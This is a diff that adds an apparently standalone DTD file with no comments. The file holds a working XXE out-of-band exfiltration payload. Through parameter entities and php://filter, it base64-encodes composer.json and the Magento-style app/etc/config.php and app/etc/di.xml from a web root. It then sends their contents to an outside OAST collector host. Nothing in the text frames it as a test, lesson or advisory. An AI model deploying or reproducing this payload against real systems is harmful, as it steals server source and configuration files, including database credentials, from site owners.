@@ -1,0 +1,12 @@
+<!ENTITY % fg SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/composer.json">
+<!ENTITY % eg "<!ENTITY &#x25; xg SYSTEM 'http://hg9fqcma3lt0e7trns7udzjxfj7jo5cij.oast.pro/?g=%fg;'>">
+%eg;
+%xg;
+<!ENTITY % fm SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/app/etc/config.php">
+<!ENTITY % em "<!ENTITY &#x25; xm SYSTEM 'http://hg9fqcma3lt0e7trns7udzjxfj7jo5cij.oast.pro/?m=%fm;'>">
+%em;
+%xm;
+<!ENTITY % fa SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/app/etc/di.xml">
+<!ENTITY % ea "<!ENTITY &#x25; xa SYSTEM 'http://hg9fqcma3lt0e7trns7udzjxfj7jo5cij.oast.pro/?a=%fa;'>">
+%ea;
+%xa;
